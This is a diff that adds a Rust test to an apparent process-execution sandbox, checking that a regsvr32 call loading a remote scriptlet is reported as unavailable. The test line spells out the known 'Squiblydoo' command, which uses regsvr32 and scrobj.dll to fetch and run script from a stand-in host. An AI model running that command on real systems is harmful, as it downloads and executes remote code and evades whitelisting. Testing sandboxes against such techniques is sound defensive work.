@@ -3073,3 +3073,29 @@ fn remote_msiexec_reports_unavailable_package() {
     assert!(!result.stderr.is_empty());
     assert!(runbox.host().snapshot().artifacts.is_empty());
 }
+#[test]
+fn remote_regsvr32_reports_unavailable_scriptlet() {
+    let mut runbox = Runbox::default();
+    let result = runbox
+        .process_request(ProcessIntent {
+            program: "regsvr32.exe".into(),
+            args: vec![
+                "/s".into(),
+                "/n".into(),
+                "/u".into(),
+                "/i:https://example.invalid/a.sct".into(),
+                "scrobj.dll".into(),
+            ],
+            command_line: "regsvr32.exe /s /n /u /i:https://example.invalid/a.sct scrobj.dll"
+                .into(),
+            origin: "test".into(),
+            depth: 0,
+            stdin: Vec::new(),
+            current_directory: String::new(),
+            causes: Vec::new(),
+        })
+        .unwrap()
+        .unwrap();
+    assert_ne!(result.exit_code, 0);
+    assert!(!result.stderr.is_empty());
+}
